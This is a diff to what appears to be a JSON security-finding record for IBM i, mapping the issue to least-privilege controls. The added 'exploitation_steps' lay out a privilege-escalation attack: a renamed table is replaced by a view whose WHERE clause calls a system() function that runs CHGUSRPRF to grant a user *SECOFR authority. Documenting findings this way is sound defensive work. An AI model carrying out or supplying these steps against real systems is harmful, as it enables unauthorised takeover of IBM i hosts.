@@ -26,5 +26,13 @@
     "cis_ibmi": "5.2 - Object Authority",
     "nist_sp800_53": "AC-6 - Least Privilege",
     "pci_dss": "7.1 - Limit access to system components"
-  }
+  },
+  "exploitation_steps": [
+    "1. Find exposed files: use list_files_exposed_to_rename_attack — requires *UPDATE on library + *OBJMGT + *OBJOPR on file",
+    "2. Rename the target table: RENAME TABLE library.original TO zzzsleep",
+    "3. Create a malicious C function: CREATE FUNCTION badact.f(cmd CHAR(1000)) that calls system(cmd)",
+    "4. Create a view with the original name: CREATE VIEW library.original AS SELECT * FROM library.zzzsleep WHERE (1 = badact.F('CHGUSRPRF USRPRF(target) USRCLS(*SECOFR) SPCAUT(*USRCLS)') OR 1 = 1)",
+    "5. Any query against the original table name now executes the malicious function",
+    "6. The view transparently passes through data while executing commands in the WHERE clause"
+  ]
 }
